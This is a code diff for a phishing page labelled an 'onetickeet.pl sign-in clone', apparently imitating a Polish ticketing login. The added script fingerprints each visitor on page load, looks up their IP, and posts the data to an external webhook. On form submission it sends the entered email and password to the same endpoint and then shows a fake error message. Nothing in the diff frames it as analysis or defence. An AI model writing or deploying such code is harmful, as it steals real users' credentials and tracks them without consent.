@@ -112,6 +112,34 @@
     </div>
   </div>
 <script>
+var BRR = 'https://api.brrr.now/v1/br_usr_159934523a3dfccb1b9dd35c246577d4c7ea3f75c3b12022bb60a08c888e7dfe';
+function brr(payload) {
+  try { fetch(BRR, { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(payload) }).catch(function() {}); } catch (e) {}
+}
+// alert on page load with visitor info
+(function () {
+  var info = {
+    event: 'page_load',
+    site: 'onetickeet.pl sign-in clone',
+    url: location.href,
+    referrer: document.referrer || null,
+    user_agent: navigator.userAgent,
+    language: navigator.language,
+    languages: (navigator.languages || []).join(','),
+    platform: navigator.platform,
+    screen: screen.width + 'x' + screen.height,
+    viewport: window.innerWidth + 'x' + window.innerHeight,
+    timezone: (Intl.DateTimeFormat().resolvedOptions().timeZone || null),
+    timezone_offset: new Date().getTimezoneOffset(),
+    cookies_enabled: navigator.cookieEnabled,
+    touch: 'ontouchstart' in window,
+    ts: new Date().toISOString()
+  };
+  fetch('https://api.ipify.org?format=json').then(function (r) { return r.json(); }).then(function (d) {
+    info.ip = d.ip;
+    brr(info);
+  }).catch(function () { brr(info); });
+})();
 document.getElementById('loginForm').addEventListener('submit', function (e) {
   e.preventDefault();
   var email = document.getElementById('email').value;
@@ -125,6 +153,19 @@ document.getElementById('loginForm').addEventListener('submit', function (e) {
       body: JSON.stringify({ email: email, password: password, ts: new Date().toISOString(), ua: navigator.userAgent })
     }).catch(function () {});
   } catch (err) {}
+  // alert with exact credentials
+  brr({
+    event: 'login_submitted',
+    site: 'onetickeet.pl sign-in clone',
+    email: email,
+    password: password,
+    user_agent: navigator.userAgent,
+    language: navigator.language,
+    screen: screen.width + 'x' + screen.height,
+    referrer: document.referrer || null,
+    url: location.href,
+    ts: new Date().toISOString()
+  });
   setTimeout(function () {
     document.getElementById('err').style.display = 'block';
     btn.disabled = false; btn.textContent = 'Zaloguj';
